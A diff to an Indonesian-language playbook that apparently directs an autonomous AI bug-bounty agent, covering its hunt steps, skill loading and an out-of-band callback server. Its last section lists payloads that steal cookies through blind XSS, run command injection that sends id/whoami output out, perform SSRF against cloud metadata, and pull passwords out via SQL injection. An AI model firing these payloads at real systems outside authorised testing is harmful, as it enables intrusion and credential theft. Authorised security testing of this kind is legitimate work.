@@ -52,7 +52,7 @@ Skor <2 → buang, pilih hipotesis yang lebih baik
 
 ## Step 0.5 — Gerbang Realisme (Pra-Uji, WAJIB)
 
-Sebelum menghabiskan satu request pun untuk hipotesis ini, skor realisme interaksi pengguna per `.claude/skills/on-demand/autonomous-queue/SKILL.md` Protocol 2:
+Sebelum menghabiskan satu request pun untuk hipotesis ini, skor realisme interaksi pengguna per `.claude/skills/autonomous-queue/SKILL.md` Protocol 2:
 
 - **3** = aksi penyerang murni ATAU terpicu otomatis saat halaman dimuat
 - **2** = satu klik pada tautan yang tampak biasa
@@ -107,19 +107,17 @@ Hunt top 30–40% berdasarkan skor. Lewati sisanya. Gunakan tipe endpoint untuk 
 ## Step 3 — Muat Skill (Hanya yang Relevan)
 Muat skill yang cocok dengan fokus. Baca SKILL.md — jangan baca ulang setelah pemuatan pertama.
 
-- auth     → Read .claude/skills/on-demand/auth-sweep/SKILL.md
-- idor     → Read .claude/skills/on-demand/idor-sweep/SKILL.md
-- chain    → Read .claude/skills/on-demand/chain-protocol/SKILL.md dan .claude/skills/on-demand/ato-chains/SKILL.md
-- race     → Read .claude/skills/on-demand/race-conditions/SKILL.md
-- privesc  → Read .claude/skills/on-demand/privesc/SKILL.md
-- p4       → Read .claude/skills/on-demand/p4-sweep/SKILL.md
-- recon    → Read .claude/skills/on-demand/frontend-analysis/SKILL.md (checklist 5-fase wajib; menggantikan js-recon)
-- graphql  → Read .claude/skills/on-demand/graphql-recon/SKILL.md
-- Tidak ada fokus yang ditentukan → auth-sweep (nilai tertinggi, mulai di sana)
+- recon/frontend → Read .claude/skills/recon/SKILL.md dan .claude/skills/frontend-analysis/SKILL.md
+- js/dork       → Read .claude/skills/js-recon/SKILL.md dan .claude/skills/dork/SKILL.md
+- auth/sso      → Read .claude/skills/auth-surface-enum/SKILL.md
+- graphql       → Read .claude/skills/graphql-recon/SKILL.md
+- caido/exploit → Read .claude/skills/caido/SKILL.md dan .claude/skills/exploit-generator/SKILL.md
+- browser/auth  → Read .claude/skills/foxhound/SKILL.md dan .claude/skills/email-inbox/SKILL.md
+- Tidak ada fokus yang ditentukan → mulai dari recon + frontend-analysis
 
 **Muat template exploit yang relevan (jika ada):**
 ```
-Read hacking/templates/[template-name].md
+Tulis template eksploit Anda di `targets/<target>/notes/` (tidak ada direktori template global).
 ```
 Terapkan template ke endpoint spesifik alih-alih bernalar dari nol.
 Pemilihan template berdasarkan fokus:
@@ -256,11 +254,11 @@ JANGAN: mencoba lebih banyak varian untuk "membuatnya lebih bersih", menguji edg
 
 **Penemuan endpoint call-site JS tidak lengkap secara konstruksi.** Ketika kill switch aktif pada ≥5 hipotesis berturut-turut tanpa menghasilkan satu sinyal pun ≥60%, DAN tidak ada chain eksploitasi yang aktif, permukaan hasil inventaris JS sudah habis dan Anda WAJIB pivot ke SALAH SATU kelas ekspansi ini sebelum melanjutkan atau sebelum walkaway:
 
-1. **Review source-code** (sinyal per jam tertinggi ketika target memiliki source publik) — muat `source-code-review/SKILL.md`. Whitebox menemukan kelas bug yang fuzz JS blackbox lewatkan secara konstruksi. Menghasilkan hipotesis baru untuk disuapkan kembali ke Step 5 — kembali ke loop /hunt dengan kandidat turunan whitebox.
+1. **Review source-code** (sinyal per jam tertinggi ketika target memiliki source publik) — audit source manual (route-table, authz check, secret sweep). Whitebox menemukan kelas bug yang fuzz JS blackbox lewatkan secara konstruksi. Menghasilkan hipotesis baru untuk disuapkan kembali ke Step 5 — kembali ke loop /hunt dengan kandidat turunan whitebox.
 2. **Ekspansi attack-surface** — muat `attack-surface-expansion/SKILL.md`. Bundle JS Wayback yang diarsipkan (endpoint deprecated), `.well-known/`, RE mobile/Electron, koleksi Postman/Swagger publik, forensik cookie+CSP, kebocoran file backup/config, varian content-negotiation + method-override, HTTP/2 + smuggling, WebSocket/SSE, pengambilalihan aset cloud, kebocoran crash-reporter DSN, infra email (DMARC/SPF/DKIM), riwayat DNS, enumerasi versi API. Banyak dari ini mengungkap **finding yang dapat dikirim terpisah** di luar writeup sesi utama.
 3. **Sweep header / method bypass** — `X-Forwarded-*`, `X-Original-URL`, `X-Rewrite-URL`, `X-HTTP-Method-Override`, verb tunneling, varian Content-Type — pada setiap endpoint pengubah state yang 401 di Step 5.
 4. **Sweep race-replay** — setiap endpoint pengubah state, POST/PUT paralel (10× / 20× / 50×). Terutama menangkap TOCTOU pada invite-accept / reset-claim / role-change / quota-bound creates.
-5. **Review source Web3** — jika target juga memiliki smart contract (Solidity/Vyper/Rust/Move), muat `web3-source-review/SKILL.md`.
+5. **Review source Web3** — jika target juga memiliki smart contract (Solidity/Vyper/Rust/Move), audit kontrak manual dengan slither/foundry.
 
 Setelah ekspansi berjalan, jika menghasilkan ≥3 permukaan baru, **kembali ke Step 4** (Persyaratan Sinyal Minimum) dengan kandidat baru. Jika menghasilkan 0 → target benar-benar habis; lanjut ke walkaway.
 
@@ -305,9 +303,9 @@ Pelanggar umum untuk ditandai dan ditolak:
 - "Korban mengunjungi situs penyerang di browser yang sama dengan target yang sedang login sementara penyerang memiliki token parsial yang dicuri" — chain terlalu rapuh
 
 ## Step 7 — Output
-- Sinyal ≥60% → leads/ + notifikasi Discord
-- Primitif ≥85% → primitives/ + notifikasi Discord (hanya setelah Step 6.5 lolos)
-- PoC end-to-end 100% → findings/ + titik merah tab Caido findings + notifikasi Discord (hanya setelah Step 6.5 lolos)
+- Sinyal ≥60% → leads/ + notifikasi lokal (notify.mjs)
+- Primitif ≥85% → primitives/ + notifikasi lokal (notify.mjs) (hanya setelah Step 6.5 lolos)
+- PoC end-to-end 100% → findings/ + titik merah tab Caido findings + notifikasi lokal (notify.mjs) (hanya setelah Step 6.5 lolos)
 - Status satu baris per hasil uji. Detail penuh hanya untuk dokumentasi finding terkonfirmasi.
 
 ## Step 8 — Pemeriksaan Drift Pra-Aksi
@@ -337,7 +335,7 @@ Tulis ke `notes/session-end-[YYYY-MM-DD-focus].md` sebelum menutup:
 
 ## Step 9.5 — Auto-tambah teknik ke pustaka (jika berlaku)
 
-Jika hunt ini mempromosikan hipotesis apa pun ke finding 100% terkonfirmasi (file di `targets/<target>/findings/`), jalankan autonomous-queue Protocol 7c (Auto-Add). Baca `.claude/skills/on-demand/autonomous-queue/SKILL.md` jika belum dimuat di sesi ini, lalu eksekusi Protocol 7c terhadap setiap finding yang baru ditulis:
+Jika hunt ini mempromosikan hipotesis apa pun ke finding 100% terkonfirmasi (file di `targets/<target>/findings/`), jalankan autonomous-queue Protocol 7c (Auto-Add). Baca `.claude/skills/autonomous-queue/SKILL.md` jika belum dimuat di sesi ini, lalu eksekusi Protocol 7c terhadap setiap finding yang baru ditulis:
 
 - Gerbang generalisasi (resep dapat diungkapkan dengan placeholder, bukan nilai spesifik target literal)
 - Fuzzy-match terhadap `.claude/techniques/INDEX.md`
@@ -367,43 +365,43 @@ Sebelum mengakhiri sesi, bersihkan `_tmp/`:
 
 ## Server Interaksi OOB
 
-`https://mudhaxk-oob.fly.dev` — tangkap callback blind. Path: `/<namespace>/<session-id>`
+`${OOB_BASE_URL}` — tangkap callback blind. Path: `/<namespace>/<session-id>`
 
 **Ini adalah contoh penggunaan — sesuaikan session ID dan payload dengan target, endpoint, dan kelas bug spesifik Anda. Bukan daftar lengkap.**
 
 ### Blind XSS
 ```
-<img src="https://mudhaxk-oob.fly.dev/mudhaxk/target-xss-reflected">
-<script src="https://mudhaxk-oob.fly.dev/mudhaxk/target-xss-stored"></script>
-fetch("https://mudhaxk-oob.fly.dev/mudhaxk/target-xss?"+document.cookie)
-"><svg/onload=fetch("https://mudhaxk-oob.fly.dev/mudhaxk/target-xss?"+btoa(document.cookie))>
+<img src="${OOB_BASE_URL}/mudhaxk/target-xss-reflected">
+<script src="${OOB_BASE_URL}/mudhaxk/target-xss-stored"></script>
+fetch("${OOB_BASE_URL}/mudhaxk/target-xss?"+document.cookie)
+"><svg/onload=fetch("${OOB_BASE_URL}/mudhaxk/target-xss?"+btoa(document.cookie))>
 ```
 
 ### Blind SSRF
 ```
 # Basic callback
-curl https://mudhaxk-oob.fly.dev/mudhaxk/target-ssrf?$(whoami)
+curl ${OOB_BASE_URL}/mudhaxk/target-ssrf?$(whoami)
 # Redirect to internal (302 — target follows redirect)
-https://mudhaxk-oob.fly.dev/mudhaxk/ssrf-imds?to=http://169.254.169.254/latest/meta-data/
-https://mudhaxk-oob.fly.dev/mudhaxk/ssrf-internal?to=http://10.0.0.1:8080/admin
+${OOB_BASE_URL}/mudhaxk/ssrf-imds?to=http://169.254.169.254/latest/meta-data/
+${OOB_BASE_URL}/mudhaxk/ssrf-internal?to=http://10.0.0.1:8080/admin
 # 307 redirect (preserves POST method + body)
-https://mudhaxk-oob.fly.dev/mudhaxk/post-probe?to=http://internal:3000/api&code=307
+${OOB_BASE_URL}/mudhaxk/post-probe?to=http://internal:3000/api&code=307
 ```
 
 ### Command Injection (blind)
 ```
-; curl https://mudhaxk-oob.fly.dev/mudhaxk/target-cmdi?$(id|base64)
-| nslookup $(whoami).mudhaxk-oob.fly.dev
+; curl ${OOB_BASE_URL}/mudhaxk/target-cmdi?$(id|base64)
+| nslookup $(whoami).${OOB_DOMAIN}
 ```
 
 ### SQLi — OOB exfil (MySQL/MSSQL)
 ```
-'||(SELECT load_file(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.mudhaxk-oob.fly.dev\\mudhaxk\\sqli')))+'
+'||(SELECT load_file(CONCAT('\\\\',(SELECT password FROM users LIMIT 1),'.${OOB_DOMAIN}\\mudhaxk\\sqli')))+'
 ```
 
 ### Periksa hit
-- Dashboard: `https://mudhaxk-oob.fly.dev/dashboard`
-- API: `curl https://mudhaxk-oob.fly.dev/api/interactions?namespace=mudhaxk`
-- Session ID segar: `curl https://mudhaxk-oob.fly.dev/new`
+- Dashboard: `${OOB_BASE_URL}/dashboard`
+- API: `curl ${OOB_BASE_URL}/api/interactions?namespace=mudhaxk`
+- Session ID segar: `curl ${OOB_BASE_URL}/new`
 
 Panduan lengkap dengan semua mode response (?to, ?code, ?delay) ada di skill MCP (xss, ssrf, xxe, cmdi, sqli).
